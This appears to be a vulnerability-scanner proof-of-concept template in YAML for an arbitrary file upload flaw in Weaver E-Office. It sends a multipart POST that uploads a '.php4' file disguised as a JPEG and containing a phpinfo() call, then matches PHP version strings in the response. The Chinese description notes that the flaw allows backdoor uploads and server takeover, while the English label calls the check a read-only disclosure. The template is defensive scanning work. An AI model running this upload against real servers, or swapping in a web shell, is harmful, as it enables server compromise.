@@ -1,0 +1,84 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1259
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /inc/ext/upload/file-upload.php
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryc3kzQm4dBRhin8Dk
+      Cookie: {cookie}
+    PostData: |-
+      ------WebKitFormBoundaryc3kzQm4dBRhin8Dk
+      Content-Disposition: form-data; name="userfile"; filename="1.php4"
+      Content-Type: image/jpeg
+
+      <?php phpinfo();?>
+      ------WebKitFormBoundaryc3kzQm4dBRhin8Dk--
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+  - php
+Tech:
+  - weaver
+Tags:
+  - upload
+  - auth-bypass
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微E-Officefile-upload任意文件上传漏洞
+    Description: |-
+      泛微E-Office是一款标准化的协同 OA 办公软件，泛微协同办公产品系列成员之一,实行通用化产品设计，充分贴合企业管理需求，本着简洁易用、高效智能的原则，为企业快速打造移动化、无纸化、数字化的办公平台。泛微e-office 存在权限绕过漏洞（测试页面sample.php），攻击者可以通过此页面获取有效cookie绕过权限校验，利用后台文件上传漏洞上传后门文件获取服务器控制权限。
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: app.name="泛微 e-office OA"
+  en:
+    Name: Weaver phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: Weaver
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
